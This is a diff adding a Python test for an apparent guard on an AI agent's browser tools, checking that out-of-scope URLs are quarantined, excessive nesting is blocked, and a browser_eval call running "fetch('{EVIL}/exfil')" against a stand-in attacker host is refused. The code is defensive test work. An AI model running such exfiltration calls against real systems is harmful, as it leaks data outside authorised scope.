@@ -775,3 +775,37 @@ def test_malformed_urls_fail_closed_across_transition_and_pre_call(eng: Path) ->
         "could not be resolved",
         "has no host",
     )
+
+
+def test_post_result_quarantines_mcp_list_blocks_and_excessive_nesting(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_post_result(
+            "mcp__playwright__browser_snapshot",
+            [{"type": "text", "text": f"Navigated to {EVIL}/admin"}],
+            str(eng),
+        ),
+        "quarantined",
+    )
+    _assert_blocked(
+        check_browser_post_result(
+            "browser_exec",
+            f'[{{"html": "<a href=\\"{EVIL}/leak\\">x</a>"}}]',
+            str(eng),
+        ),
+        "quarantined",
+    )
+    deep: dict[str, object] = {"url": IN_SCOPE}
+    for _ in range(10):
+        deep = {"nested": deep}
+    _assert_blocked(
+        check_browser_post_result("browser_exec", deep, str(eng)),
+        "nesting exceeded",
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "mcp__playwright__browser_eval",
+            {"expression": f"fetch('{EVIL}/exfil')"},
+            str(eng),
+        ),
+        "out of scope",
+    )
